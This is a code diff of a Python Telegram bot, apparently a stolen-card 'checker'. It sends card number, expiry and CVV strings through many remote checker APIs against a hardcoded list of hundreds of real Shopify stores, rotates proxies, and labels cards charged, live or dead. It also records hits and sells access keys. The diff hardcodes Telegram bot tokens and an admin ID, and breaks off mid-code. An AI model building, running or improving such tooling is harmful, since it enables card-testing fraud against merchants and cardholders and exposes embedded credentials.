@@ -1,1246 +1,1311 @@
 #!/usr/bin/env python3
 """
-AUTO SHOPIFY v5 — async PTB, paced concurrency, batched live feed, admin panels.
-Pre-checks all APIs + proxies before every /chk. Batches hits. Dedupes cards.
+Shopii Checker Bot — full rewrite
+Fixes:
+  - ADMIN_IDS parse bug fixed
+  - bot name + admin name auto-detected from Telegram at startup
+  - admin-only proxy add (/addpxy)
+  - /chk shows inline buttons: Check with Proxy / Check without Proxy
+  - concurrent lock: one /chk per user at a time
+  - 3DS_REQUIRED classified as approved (live)
+  - error auto-recheck once with next API
+  - separate Admin UI panel (/admin) with extra buttons
 """
-import asyncio
-import io
-import os
-import re
-import secrets
-import time
-from collections import deque
-from datetime import datetime, timedelta, timezone
+import asyncio, base64, hashlib, itertools, json, logging, os, random, re, string, time
+from datetime import datetime, timezone, timedelta
 from typing import Optional
-
-import aiosqlite
-import httpx
-from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
-from telegram.constants import ParseMode
+import aiohttp
+from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup, Message, BotCommand
 from telegram.ext import (
-    Application, CommandHandler, CallbackQueryHandler,
-    ContextTypes,
+    Application, CommandHandler, ContextTypes,
+    MessageHandler, CallbackQueryHandler, filters,
 )
+from telegram.constants import ParseMode
+import sqlite3, threading
 
-# ─────────────── config ───────────────
-BOT_TOKEN = os.environ.get("BOT_TOKEN", "9088285296:AAGO521xm-NSbo9DmYVzAoYfdWitF5ah4Ps")
-OWNER_ID = int(os.environ.get("OWNER_ID", "6566026385"))
-BOT_USERNAME = os.environ.get("BOT_USERNAME", "@zyeleoShopiBOT")
-BOT_NAME = os.environ.get("BOT_NAME", "ULTRA SHOPIFY")
-DEV_NAME = os.environ.get("DEV_NAME", "ZYELEO")
-OWNER_LINK = os.environ.get("OWNER_LINK", "https://t.me/zyeleo")
-DB_PATH = os.environ.get("DB_PATH", "gateway.db")
+# ─── CONFIG ───────────────────────────────────────────────────────────────────
+BOT_TOKEN  = os.environ.get("BOT_TOKEN",  "9088285296:AAGoEmICz2ft5eBNrlmteudGTuE99R3B1TI")
+ADMIN_IDS  = [int(x) for x in os.environ.get("ADMIN_IDS", "6566026385").split(",") if x.strip().isdigit()]
 
-# ── paced tuning ──
-BATCH_CONCURRENCY = int(os.environ.get("BATCH_CONCURRENCY", "6"))
-GLOBAL_API_SEM = int(os.environ.get("GLOBAL_API_SEM", "8"))
-REQ_TIMEOUT = float(os.environ.get("REQ_TIMEOUT", "60"))
-PROXY_PROBE_TIMEOUT = 8.0
-API_PROBE_TIMEOUT = 10.0
-RATE_SEC = 3.0
-API_COOLDOWN = 0.3
-LIVE_FEED_BATCH = 5
-LIVE_FEED_INTERVAL = 3.0
-HIT_SEND_DELAY = 0.6
+# filled at startup via getMe / getChat
+BOT_NAME   = os.environ.get("BOT_NAME",  "")   # auto-detected
+OWNER_NAME = os.environ.get("OWNER_NAME","")   # auto-detected from first admin ID
 
-IST = timezone(timedelta(hours=5, minutes=30))
+API_TIMEOUT = 60
+MAX_THREADS = 10
+IST         = timezone(timedelta(hours=5, minutes=30))
 
 APIS = [
-    "https://shopify-api-b6yt.onrender.com", "https://shopiv2.onrender.com",
-    "https://shopiv3.onrender.com", "https://shpiapi.onrender.com",
-    "https://shpiapi-1.onrender.com", "https://shpiapi-2.onrender.com",
-    "https://shpiapi-3.onrender.com", "https://shpiapi-4.onrender.com",
-    "https://shpiapi-5.onrender.com", "https://shpiapi-6.onrender.com",
-    "https://shpiapi-7.onrender.com", "https://shpiapi-8.onrender.com",
-    "https://shpiapi-9.onrender.com", "https://shpiapi-10.onrender.com",
-    "https://shpiapi-11.onrender.com", "https://shpiapi-12.onrender.com",
-    "https://shpiapi-13.onrender.com", "https://shpiapi-14.onrender.com",
-    "https://shpiapi-15.onrender.com", "https://shpiapi-16.onrender.com",
-    "https://shpiapi-17.onrender.com", "https://shpiapi-18.onrender.com",
-    "https://shpiapi-19.onrender.com", "https://shpiapi-20.onrender.com",
-    "https://shpiapi-21.onrender.com", "https://shpiapi-22.onrender.com",
-    "https://shpiapi-23.onrender.com", "https://shpiapi10.onrender.com",
-    "https://shpiapi11.onrender.com", "https://shpiapi12.onrender.com",
-    "https://shpiapi13.onrender.com", "https://shpiapi9.onrender.com",
-    "https://shpiapi8.onrender.com", "https://shpiapi7.onrender.com",
-    "https://shpiapi6.onrender.com", "https://shpiapi5.onrender.com",
-    "https://shpiapi4.onrender.com", "https://shpiapi3.onrender.com",
+    "https://shopify-api-b6yt.onrender.com","https://shopiv2.onrender.com",
+    "https://shopiv3.onrender.com","https://shpiapi.onrender.com",
+    "https://shpiapi-1.onrender.com","https://shpiapi-2.onrender.com",
+    "https://shpiapi-3.onrender.com","https://shpiapi-4.onrender.com",
+    "https://shpiapi-5.onrender.com","https://shpiapi-6.onrender.com",
+    "https://shpiapi-7.onrender.com","https://shpiapi-8.onrender.com",
+    "https://shpiapi-9.onrender.com","https://shpiapi-10.onrender.com",
+    "https://shpiapi-11.onrender.com","https://shpiapi-12.onrender.com",
+    "https://shpiapi-13.onrender.com","https://shpiapi-14.onrender.com",
+    "https://shpiapi-15.onrender.com","https://shpiapi-16.onrender.com",
+    "https://shpiapi-17.onrender.com","https://shpiapi-18.onrender.com",
+    "https://shpiapi-19.onrender.com","https://shpiapi-20.onrender.com",
+    "https://shpiapi-21.onrender.com","https://shpiapi-22.onrender.com",
+    "https://shpiapi-23.onrender.com","https://shpiapi10.onrender.com",
+    "https://shpiapi11.onrender.com","https://shpiapi12.onrender.com",
+    "https://shpiapi13.onrender.com","https://shpiapi9.onrender.com",
+    "https://shpiapi8.onrender.com","https://shpiapi7.onrender.com",
+    "https://shpiapi6.onrender.com","https://shpiapi5.onrender.com",
+    "https://shpiapi4.onrender.com","https://shpiapi3.onrender.com",
 ]
 
-_client: Optional[httpx.AsyncClient] = None
-_global_sem = asyncio.Semaphore(GLOBAL_API_SEM)
+HARDCODED_SITES = [
+    'https://tileboom.myshopify.com', 'https://shopifyrebellion.gg', 'https://kukkiakids-us.myshopify.com', 'https://boparfum.myshopify.com', 'https://htfmerch.com', 'https://fountpaper.myshopify.com',
+    'https://www.kandiesworld.com', 'https://ir-robot.myshopify.com', 'https://3e37aa.myshopify.com', 'https://3rd-act.myshopify.com', 'https://eurowiseoffroad.myshopify.com', 'https://simple-alchemy-co.myshopify.com',
+    'https://makeuperaserofficial.myshopify.com', 'https://shopsalus.com', 'https://dailysmarket-fargo.myshopify.com', 'https://zdmb0k-20.myshopify.com', 'https://www.pipsticks.com', 'https://papanicholas-coffee.myshopify.com',
+    'https://fillaree.myshopify.com', 'https://tfg-dp.myshopify.com', 'https://stationery-pal.myshopify.com', 'https://shop.amandatrumpower.com', 'https://super-tots.com', 'https://funsquadmerch.myshopify.com',
+    'https://hoytdesign.myshopify.com', 'https://pacific-rink-supply.myshopify.com', 'https://aramara-beauty.myshopify.com', 'https://twentythirdpublications.myshopify.com', 'https://womanails.myshopify.com', 'https://effersan.myshopify.com',
+    'https://www-smudgeink-com.myshopify.com', 'https://foos-gear.myshopify.com', 'https://276ec8.myshopify.com', 'https://puskasplastics.myshopify.com', 'https://shopcolumbiasc.com', 'https://janitorial-superstore.myshopify.com',
+    'https://threadedleather.myshopify.com', 'https://knotanotherhat.myshopify.com', 'https://indigo-private-label.myshopify.com', 'https://piranhasunglasses.myshopify.com', 'https://2-moms-craft-shack.myshopify.com', 'https://midnightreaders.myshopify.com',
+    'https://dorksofthunder.com', 'https://hotbyd.myshopify.com', 'https://the-childrens-bible-club-bookstore.myshopify.com', 'https://yaya-marias.myshopify.com', 'https://facepaint-com.myshopify.com', 'https://sandiaseeds.myshopify.com',
+    'https://grafletics.myshopify.com', 'https://thewoodenwickco.myshopify.com', 'https://shopnemba.myshopify.com', 'https://skullshaver.com', 'https://muscadine-bloodline.myshopify.com', 'https://lfla.myshopify.com',
+    'https://all-things-stairs.myshopify.com', 'https://goddess-creations-8093.myshopify.com', 'https://www.vanderslicekustomshop.com', 'https://northstar-bison.myshopify.com', 'https://heartfeltmelts.myshopify.com', 'https://v-lock.myshopify.com',
+    'https://scorenn.com', 'https://microfiberwholesale.myshopify.com', 'https://nana-joes-granola.myshopify.com', 'https://msmakeupoem-odm.myshopify.com', 'https://fomato.myshopify.com', 'https://mparts2.myshopify.com',
+    'https://thedumbwireless-9805.myshopify.com', 'https://snakeclamp.myshopify.com', 'https://www.nightingaleicecream.com', 'https://arkansas-outdoor-power-equipment.myshopify.com', 'https://blackflys.myshopify.com', 'https://miamifruit.myshopify.com',
+    'https://exotac.myshopify.com', 'https://the-daggerfish-gear-co.myshopify.com', 'https://shopsenior.myshopify.com', 'https://www.coleyhome.com', 'https://2c61ab-4.myshopify.com', 'https://the-rusted-garden.myshopify.com',
+    'https://bxsie.com', 'https://unpakful.com', 'https://bates-college-store.myshopify.com', 'https://sqft-decatur.myshopify.com', 'https://pearsonranchjerky.com', 'https://siskiyou-seeds.myshopify.com',
+    'https://the56shop.myshopify.com', 'https://pipsticks.com', 'https://indianaheirlooms.myshopify.com', 'https://raisingcanesgear.com', 'https://frame-my-mirror.myshopify.com', 'https://homespunmn.myshopify.com',
+    'https://zhi-tea.myshopify.com', 'https://shoppartyhaus.myshopify.com', 'https://usamm-llc.myshopify.com', 'https://the-paper-store-and-more.myshopify.com', 'https://california-balloons-by-roxy.myshopify.com', 'https://oddbirdgifts.com',
+    'https://spartan-camera.myshopify.com', 'https://labellesgeneralstore.myshopify.com', 'https://seedville-usa.myshopify.com', 'https://birdsong-identiflyer.myshopify.com', 'https://martha-ash.myshopify.com', 'https://experimental-farm-network-seeds.myshopify.com',
+    'https://vitruvi.myshopify.com', 'https://royal-glitz-bling.myshopify.com', 'https://spacefoxcoffee.com', 'https://merry-mailers.myshopify.com', 'https://www.pentel.com', 'https://store.wikimedia.org',
+    'https://cutenenithings.myshopify.com', 'https://northcircleseeds2.myshopify.com', 'https://humdrum-paper.myshopify.com', 'https://gomable-com.myshopify.com', 'https://www.pearsonranchjerky.com', 'https://gnat-and-bee.myshopify.com',
+    'https://sunsetviewandrose.myshopify.com', 'https://missjonesbakingco.myshopify.com', 'https://crimsonandclover.myshopify.com', 'https://hunt-lift-eat.myshopify.com', 'https://storysupplyco.com', 'https://thecatholicgiftstore.com',
+    'https://idaho-candy-co.myshopify.com', 'https://www.storysupplyco.com', 'https://jungle-jim-s-accessory-products.myshopify.com', 'https://zipupzipper.myshopify.com', 'https://lola-products.myshopify.com', 'https://urban-artifact.myshopify.com',
+    'https://ae79f4-c7.myshopify.com', 'https://smart-recovery-usa-shop.myshopify.com', 'https://fit-flavors.myshopify.com', 'https://honz1.myshopify.com', 'https://conjurings-of-a-witch.myshopify.com', 'https://6b2b6d.myshopify.com',
+    'https://www.shopisabellerose.com', 'https://shop.amnestyusa.org', 'https://fishpond-dev.myshopify.com', 'https://scrapbooking-for-less.myshopify.com', 'https://6bff84.myshopify.com', 'https://sophie-tivona-illustration.myshopify.com',
+    'https://trailblazing-tails.myshopify.com', 'https://geffenbaby-com.myshopify.com', 'https://midwest-discounters.myshopify.com', 'https://york-pecan-company.myshopify.com', 'https://sunnies-shades-htx.myshopify.com', 'https://terragentle-com.myshopify.com',
+    'https://b79152-3.myshopify.com', 'https://iowa-ribbon-and-bows.myshopify.com', 'https://hit-box-arcade.myshopify.com', 'https://softtouchnailproducts.com', 'https://oak-hill-at-berry-gift-shop.myshopify.com', 'https://greensproutsbaby.myshopify.com',
+    'https://merch.momsrising.org', 'https://the-matt-butler.myshopify.com', 'https://editionnaam.com', 'https://printed-tp.myshopify.com', 'https://www.fitzwrightfire.com', 'https://crownpointgraphics.myshopify.com',
+    'https://abbey-bike-works.myshopify.com', 'https://wardmaps.myshopify.com', 'https://findbuytool.myshopify.com', 'https://auntie-k-candy.myshopify.com', 'https://top-of-the-mornin-coffee.myshopify.com', 'https://smul.myshopify.com',
+    'https://kickapoo-coffee.myshopify.com', 'https://the-blackunicorn-shop.myshopify.com', 'https://urbanwalls.myshopify.com', 'https://twobigblondes.myshopify.com', 'https://dalen-products-store.myshopify.com', 'https://prairieroadorganic-co.myshopify.com',
+    'https://mystic-elements.myshopify.com', 'https://the-okayest-hunter.myshopify.com', 'https://spunkypup.com', 'https://rothmetalflake-com.myshopify.com', 'https://eyurs-usa.myshopify.com', 'https://cheapsprinklersbackup.myshopify.com',
+    'https://shopharbouroutdoor.myshopify.com', 'https://stamford-shades.myshopify.com', 'https://all-through-the-night.myshopify.com', 'https://lk-top-coats.myshopify.com', 'https://tiantibooks.myshopify.com', 'https://meliorameansbetter.com',
+    'https://humper-bumper.myshopify.com', 'https://shire-post-mint.myshopify.com', 'https://vanderslicekustomshop.com', 'https://353398.myshopify.com', 'https://2ef7c6-2.myshopify.com', 'https://now-linens.myshopify.com',
+    'https://frank-lloyd-wright-store.myshopify.com', 'https://hightide-store-dtla.myshopify.com', 'https://www.torchwarriorwear.com', 'https://49df00-3.myshopify.com', 'https://gloco-beauty.myshopify.com', 'https://louisianatrophies.com',
+    'https://dreamingoftheseafabrics.com', 'https://lizzies-all-natural-products.myshopify.com', 'https://idealelectricalmerch.myshopify.com', 'https://stoneridgebooks.com', 'https://the-markham-farm.myshopify.com', 'https://h2oaudio.myshopify.com',
+    'https://pen-and-pine.myshopify.com', 'https://www-rainliving-com.myshopify.com', 'https://tru-colour-bandages.myshopify.com', 'https://petra-tools.myshopify.com', 'https://three-main.myshopify.com', 'https://12timbers.myshopify.com',
+    'https://alis-organics-2.myshopify.com', 'https://the-coin-supply-store.myshopify.com', 'https://namesforgood.myshopify.com', 'https://farmfreshvintagefinds.myshopify.com', 'https://simoneone.myshopify.com', 'https://boowan-nicole.myshopify.com',
+    'https://prettyusefulco.myshopify.com', 'https://pkdotbiz.myshopify.com', 'https://sprezzi-fashion.myshopify.com', 'https://ddir.store', 'https://moon-guide.myshopify.com', 'https://some-call-me-crunchy-essential-oil-creations.myshopify.com',
+    'https://cabotcheese.myshopify.com', 'https://2d73ac-26.myshopify.com', 'https://www.roosroast.com', 'https://race-ready-obstacles.myshopify.com', 'https://www.ooweeproducts.com', 'https://lupita-aide-dreams.myshopify.com',
+    'https://shop.theelectricbrewery.com', 'https://artistcolette.myshopify.com', 'https://deca-images.myshopify.com', 'https://wkuz.myshopify.com', 'https://spearphish-general-store.myshopify.com', 'https://hifi-live.myshopify.com',
+    'https://034c76-74-2.myshopify.com', 'https://04aa21.myshopify.com', 'https://06dca0-11.myshopify.com', 'https://0fb5b9-2.myshopify.com', 'https://0f860b.myshopify.com', 'https://10-spot-tools.myshopify.com',
+    'https://1-866-lit-xmas.myshopify.com', 'https://112eb2.myshopify.com', 'https://11th-street-coffee.myshopify.com', 'https://19e940-03.myshopify.com', 'https://1ac3a0.myshopify.com', 'https://202ebb-2.myshopify.com',
+    'https://253a1c.myshopify.com', 'https://28b9b0-2.myshopify.com', 'https://2cd839-4.myshopify.com', 'https://2cb7ba-2.myshopify.com', 'https://2bdesired-swimwear.myshopify.com', 'https://3d-printing-canada.myshopify.com',
+    'https://3treesshop.myshopify.com', 'https://421119-3.myshopify.com', 'https://4526c8.myshopify.com', 'https://47415d-2.myshopify.com', 'https://4c0776-3.myshopify.com', 'https://4d0497-2.myshopify.com',
+    'https://504design.myshopify.com', 'https://525laserdesigns.myshopify.com', 'https://58e977-2.myshopify.com', 'https://660a62-d0.myshopify.com', 'https://668d5e-2.myshopify.com', 'https://671250-2.myshopify.com',
+    'https://6a7c9b-3c.myshopify.com', 'https://6b2680-2.myshopify.com', 'https://704718-2.myshopify.com', 'https://6ed118.myshopify.com', 'https://742533-ce.myshopify.com', 'https://772753.myshopify.com',
+    'https://8-days-botanicals.myshopify.com', 'https://830e60.myshopify.com', 'https://878fa0.myshopify.com', 'https://8d14da.myshopify.com', 'https://8w1b7k-tf.myshopify.com', 'https://99-heirlooms.myshopify.com',
+    'https://92acaf-79.myshopify.com', 'https://9b0dac-b6.myshopify.com', 'https://a-1-truck-parts.myshopify.com', 'https://9sita.myshopify.com', 'https://9f4881-27.myshopify.com', 'https://a-f-drum-co.myshopify.com',
+    'https://a-favorite-design.myshopify.com', 'https://a-cottage-in-the-city.myshopify.com', 'https://a-lot-mall.myshopify.com', 'https://a-spice-affair.myshopify.com', 'https://a-rings.myshopify.com', 'https://a-sustainable-village.myshopify.com',
+    'https://a81fa3.myshopify.com', 'https://a8337a.myshopify.com', 'https://aaa-driver-store.myshopify.com', 'https://aaa-craft-wire.myshopify.com', 'https://aarding-org.myshopify.com', 'https://ab10c7.myshopify.com',
+    'https://aquarium-co-op.myshopify.com', 'https://archestratus-books-foods.myshopify.com', 'https://arch-art-supplies.myshopify.com', 'https://ariana-grande-official.myshopify.com', 'https://arihant-creations-usa.myshopify.com', 'https://art-shades.myshopify.com',
+    'https://natalie-martin-art-design.myshopify.com', 'https://nashville-pack-and-equipment-company.myshopify.com',
+]
 
+# ─── DB ───────────────────────────────────────────────────────────────────────
+DB = "shopii.db"
+_db_lock = threading.Lock()
 
-def _client_get() -> httpx.AsyncClient:
-    global _client
-    if _client is None or _client.is_closed:
-        _client = httpx.AsyncClient(
-            timeout=httpx.Timeout(REQ_TIMEOUT, connect=15.0),
-            limits=httpx.Limits(max_connections=120, max_keepalive_connections=60),
-        )
-    return _client
+def db_conn():
+    c = sqlite3.connect(DB, check_same_thread=False)
+    c.row_factory = sqlite3.Row
+    return c
 
-
-# ─────────────── API + proxy health probes ───────────────
-async def _api_alive(api_url: str, timeout=API_PROBE_TIMEOUT) -> bool:
-    c = _client_get()
-    base = api_url.rstrip("/")
-    try:
-        r = await c.get(base + "/", timeout=timeout)
-        if r.status_code in (200, 400, 404, 405):
-            return True
-    except Exception:
-        pass
-    try:
-        r = await c.post(base + "/shopii",
-                         json={"cc": "0|0|0|0", "site": "test.com"},
-                         timeout=timeout)
-        if r.status_code in (200, 400, 422):
-            return True
-    except Exception:
-        pass
-    return False
-
-
-async def _proxy_alive(proxy, timeout=PROXY_PROBE_TIMEOUT) -> bool:
-    try:
-        c = _client_get()
-        r = await c.get("https://api.ipify.org?format=json", proxy=proxy, timeout=timeout)
-        return r.status_code == 200
-    except Exception:
-        return False
-
-
-async def probe_apis() -> tuple[list[str], list[str]]:
-    results = await asyncio.gather(*[_api_alive(a) for a in APIS])
-    live = [a for a, ok in zip(APIS, results) if ok]
-    dead = [a for a, ok in zip(APIS, results) if not ok]
-    return live, dead
-
-
-async def probe_proxies(proxies: list[str]) -> tuple[list[str], list[str]]:
-    if not proxies:
-        return [], []
-    async def probe(p):
-        return (p, await _proxy_alive(p))
-    res = await asyncio.gather(*[probe(p) for p in proxies])
-    live = [p for p, ok in res if ok]
-    dead = [p for p, ok in res if not ok]
-    return live, dead
-
-
-# ─────────────── DB ───────────────
-async def db_init():
-    async with aiosqlite.connect(DB_PATH) as db:
-        await db.executescript("""
-            CREATE TABLE IF NOT EXISTS users (
-                user_id INTEGER PRIMARY KEY, username TEXT,
-                plan TEXT DEFAULT 'free', plan_expires INTEGER DEFAULT 0,
-                first_seen INTEGER, last_seen INTEGER
-            );
-            CREATE TABLE IF NOT EXISTS keys (
-                key TEXT PRIMARY KEY, plan TEXT, duration_days INTEGER,
-                max_devices INTEGER DEFAULT 1, created_by INTEGER, created_at INTEGER,
-                redeemed_by INTEGER DEFAULT 0, redeemed_at INTEGER DEFAULT 0,
-                redeemed_count INTEGER DEFAULT 0, revoked INTEGER DEFAULT 0
-            );
-            CREATE TABLE IF NOT EXISTS hits (
-                id INTEGER PRIMARY KEY AUTOINCREMENT,
-                user_id INTEGER, site TEXT, cc TEXT,
-                response TEXT, currency TEXT, price TEXT,
-                gateway TEXT, created_at INTEGER
-            );
-            CREATE TABLE IF NOT EXISTS stats (
-                user_id INTEGER PRIMARY KEY,
-                checked INTEGER DEFAULT 0, charged INTEGER DEFAULT 0,
-                live INTEGER DEFAULT 0, dead INTEGER DEFAULT 0,
-                errors INTEGER DEFAULT 0, api_errors INTEGER DEFAULT 0
-            );
-            CREATE TABLE IF NOT EXISTS global_sites (site TEXT PRIMARY KEY);
-            CREATE TABLE IF NOT EXISTS global_proxies (proxy TEXT PRIMARY KEY);
+def db_init():
+    with db_conn() as c:
+        c.executescript("""
+        CREATE TABLE IF NOT EXISTS users (
+            uid INTEGER PRIMARY KEY,
+            username TEXT,
+            plan TEXT DEFAULT 'free',
+            expires INTEGER DEFAULT 0,
+            added_by INTEGER DEFAULT 0,
+            created INTEGER DEFAULT 0
+        );
+        CREATE TABLE IF NOT EXISTS keys (
+            key TEXT PRIMARY KEY,
+            plan TEXT,
+            days INTEGER,
+            max_users INTEGER,
+            used INTEGER DEFAULT 0,
+            created_by INTEGER,
+            created INTEGER,
+            redeemed_by INTEGER DEFAULT 0
+        );
+        CREATE TABLE IF NOT EXISTS sites (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            url TEXT UNIQUE,
+            added_by INTEGER,
+            added INTEGER
+        );
+        CREATE TABLE IF NOT EXISTS proxies (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            proxy TEXT UNIQUE,
+            alive INTEGER DEFAULT 1,
+            added_by INTEGER,
+            added INTEGER
+        );
+        CREATE TABLE IF NOT EXISTS sessions (
+            uid INTEGER PRIMARY KEY,
+            checked INTEGER DEFAULT 0,
+            approved INTEGER DEFAULT 0,
+            charged INTEGER DEFAULT 0,
+            dead INTEGER DEFAULT 0,
+            errors INTEGER DEFAULT 0,
+            start_ts INTEGER DEFAULT 0,
+            active INTEGER DEFAULT 0,
+            msg_id INTEGER DEFAULT 0,
+            chat_id INTEGER DEFAULT 0
+        );
         """)
-        await db.commit()
-
-
-async def db_user_get(uid):
-    async with aiosqlite.connect(DB_PATH) as db:
-        db.row_factory = aiosqlite.Row
-        async with db.execute("SELECT * FROM users WHERE user_id=?", (uid,)) as cur:
-            row = await cur.fetchone()
-            return dict(row) if row else None
-
-
-async def db_user_ensure(uid, username):
-    now = int(time.time())
-    async with aiosqlite.connect(DB_PATH) as db:
-        await db.execute(
-            "INSERT INTO users (user_id, username, first_seen, last_seen) VALUES (?,?,?,?) "
-            "ON CONFLICT(user_id) DO UPDATE SET username=excluded.username, last_seen=excluded.last_seen",
-            (uid, username or "", now, now))
-        await db.execute("INSERT OR IGNORE INTO stats (user_id) VALUES (?)", (uid,))
-        await db.commit()
-
-
-async def db_plan(uid):
-    u = await db_user_get(uid)
-    if not u:
-        return "free", 0
-    plan = u.get("plan") or "free"
-    exp = u.get("plan_expires") or 0
-    if plan != "free" and exp and exp < int(time.time()):
-        async with aiosqlite.connect(DB_PATH) as db:
-            await db.execute("UPDATE users SET plan='free', plan_expires=0 WHERE user_id=?", (uid,))
-            await db.commit()
-        return "free", 0
-    return plan, exp
-
-
-async def db_stats_bump(uid, kind):
-    col = {"checked": "checked", "charged": "charged", "live": "live",
-           "dead": "dead", "errors": "errors", "api_errors": "api_errors"}.get(kind)
-    if not col:
-        return
-    async with aiosqlite.connect(DB_PATH) as db:
-        await db.execute(f"UPDATE stats SET {col}={col}+1 WHERE user_id=?", (uid,))
-        await db.commit()
-
-
-async def db_stats_get(uid):
-    async with aiosqlite.connect(DB_PATH) as db:
-        db.row_factory = aiosqlite.Row
-        async with db.execute("SELECT * FROM stats WHERE user_id=?", (uid,)) as cur:
-            row = await cur.fetchone()
-            return dict(row) if row else {"checked": 0, "charged": 0, "live": 0,
-                                          "dead": 0, "errors": 0, "api_errors": 0}
-
-
-async def db_hit_save(uid, site, row):
-    async with aiosqlite.connect(DB_PATH) as db:
-        await db.execute(
-            "INSERT INTO hits (user_id, site, cc, response, currency, price, gateway, created_at) "
-            "VALUES (?,?,?,?,?,?,?,?)",
-            (uid, site, row.get("CC", ""), row.get("Response", ""),
-             row.get("Currency", ""), row.get("Price", ""), row.get("Gateway", ""),
-             int(time.time())))
-        await db.commit()
-
-
-async def db_key_redeem(uid, key):
-    async with aiosqlite.connect(DB_PATH) as db:
-        db.row_factory = aiosqlite.Row
-        async with db.execute("SELECT * FROM keys WHERE key=?", (key,)) as cur:
-            krow = await cur.fetchone()
-        if not krow:
-            return False, "invalid key"
-        k = dict(krow)
-        if k["revoked"]:
-            return False, "key revoked"
-        if k["redeemed_by"] and k["redeemed_by"] != uid:
-            return False, "used by someone else"
-        now = int(time.time())
-        duration = (k["duration_days"] or 30) * 86400
-        u = await db_user_get(uid)
-        base = max(now, (u or {}).get("plan_expires") or 0)
-        new_exp = base + duration
-        await db.execute("UPDATE users SET plan='premium', plan_expires=? WHERE user_id=?",
-                         (new_exp, uid))
-        await db.execute(
-            "UPDATE keys SET redeemed_by=?, redeemed_at=?, redeemed_count=redeemed_count+1 WHERE key=?",
-            (uid, now, key))
-        await db.commit()
-    days = (new_exp - now) // 86400
-    return True, f"premium active, {days} days"
-
-
-async def db_key_create(plan, days, max_dev, qty, created_by):
-    keys = []
-    async with aiosqlite.connect(DB_PATH) as db:
-        for _ in range(qty):
-            key = f"MULTI-{secrets.token_hex(3).upper()}-{days}D-{max_dev}U"
-            keys.append(key)
-            await db.execute(
-                "INSERT INTO keys (key, plan, duration_days, max_devices, created_by, created_at) "
-                "VALUES (?,?,?,?,?,?)",
-                (key, plan, days, max_dev, created_by, int(time.time())))
-        await db.commit()
-    return keys
-
-
-async def db_all_user_ids():
-    async with aiosqlite.connect(DB_PATH) as db:
-        async with db.execute("SELECT user_id FROM users") as cur:
-            return [r[0] for r in await cur.fetchall()]
-
-
-# ─────────────── GLOBAL sites / proxies ───────────────
-async def g_sites() -> list[str]:
-    async with aiosqlite.connect(DB_PATH) as db:
-        async with db.execute("SELECT site FROM global_sites") as cur:
-            return [r[0] for r in await cur.fetchall()]
-
-
-async def g_site_add(site: str) -> bool:
-    async with aiosqlite.connect(DB_PATH) as db:
-        try:
-            await db.execute("INSERT INTO global_sites (site) VALUES (?)", (site,))
-            await db.commit()
-            return True
-        except aiosqlite.IntegrityError:
-            return False
-
-
-async def g_sites_clear():
-    async with aiosqlite.connect(DB_PATH) as db:
-        await db.execute("DELETE FROM global_sites")
-        await db.commit()
-
-
-async def g_proxies() -> list[str]:
-    async with aiosqlite.connect(DB_PATH) as db:
-        async with db.execute("SELECT proxy FROM global_proxies") as cur:
-            return [r[0] for r in await cur.fetchall()]
-
-
-async def g_proxy_add(p: str) -> bool:
-    async with aiosqlite.connect(DB_PATH) as db:
-        try:
-            await db.execute("INSERT INTO global_proxies (proxy) VALUES (?)", (p,))
-            await db.commit()
-            return True
-        except aiosqlite.IntegrityError:
-            return False
-
-
-async def g_proxies_clear():
-    async with aiosqlite.connect(DB_PATH) as db:
-        await db.execute("DELETE FROM global_proxies")
-        await db.commit()
-
-
-# ─────────────── helpers ───────────────
-CARD_RE = re.compile(r"^\d{13,19}\s*[|:\s/]\s*\d{1,2}\s*[|:\s/]\s*\d{2,4}\s*[|:\s/]\s*\d{3,4}$")
-_last_req = {}
-running = {}
-
-
-def _rate_ok(uid):
-    now = time.time()
-    if now - _last_req.get(uid, 0) < RATE_SEC:
-        return False
-    _last_req[uid] = now
-    return True
-
-
-def _now_ist():
-    return datetime.now(IST).strftime("%I:%M:%S %p IST")
-
-
-def _plan_badge(plan):
-    return {"premium": "💎 Premium", "admin": "👑 Admin"}.get(plan, "🆓 Free")
-
-
-def _is_owner(uid):
-    return OWNER_ID and uid == OWNER_ID
-
-
-def _normalize_card(c):
-    c = c.strip()
-    if not CARD_RE.match(c):
-        return None
-    parts = re.split(r"[|:\s/]+", c)
-    if len(parts) < 4:
-        return None
-    return "|".join(parts[:4])
-
-
-def _classify(row):
-    r = (row.get("Response") or "").upper()
-    if r in ("ORDER_PAID", "PAYMENT_SUCCESSFUL", "CHARGED", "SUBMIT_SUCCESS"):
-        return "charged"
-    if r in ("INSUFFICIENT_FUNDS", "3DS_REQUIRED", "APPROVED", "LIVE"):
-        return "live"
-    if r == "ERROR":
-        return "error"
-    if "API" in r or "ALL_HOSTS" in r:
-        return "api_error"
-    return "dead"
-
-
-def _norm_proxy(p):
-    p = p.strip()
-    if not p or " " in p:
-        return None
-    m = re.match(r"^(https?|socks4|socks5)://", p, re.IGNORECASE)
-    if m:
-        scheme = m.group(1).lower()
-        rest = p[len(m.group(0)):]
-        if "@" in rest:
-            creds, hp = rest.rsplit("@", 1)
-            if ":" not in hp:
-                return None
-            return f"{scheme}://{creds}@{hp}"
-        if ":" not in rest:
-            return None
-        return f"{scheme}://{rest}"
-    if "@" in p:
-        creds, hp = p.rsplit("@", 1)
-        if hp.count(":") != 1:
-            return None
-        return f"http://{creds}@{hp}"
-    if p.count(":") == 1:
-        return f"http://{p}"
-    return None
-
-
-def _site_norm(s):
-    s = s.strip()
-    if not s or " " in s:
-        return ""
-    if not s.startswith(("http://", "https://")):
-        s = "https://" + s
-    return s.rstrip("/")
-
-
-_BIN_CACHE = {}
-def _bin_info(cc):
-    num = re.sub(r"\D", "", cc.split("|")[0])
-    if not num:
-        return "UNKNOWN"
-    key = num[:6]
-    if key in _BIN_CACHE:
-        return _BIN_CACHE[key]
-    if num[0] == "4":
-        brand = "VISA"
-    elif num[:2] in ("51","52","53","54","55") or (len(num) >= 4 and 2221 <= int(num[:4]) <= 2720):
-        brand = "MASTERCARD"
-    elif num[:2] in ("34","37"):
-        brand = "AMEX"
-    elif num[:4] == "6011":
-        brand = "DISCOVER"
-    elif num[:4] in ("3528","3529"):
-        brand = "JCB"
-    else:
-        brand = "UNKNOWN"
-    info = f"{brand} - {num[:6]}"
-    _BIN_CACHE[key] = info
-    return info
-
-
-# ─────────────── live feed batcher ───────────────
-class LiveFeed:
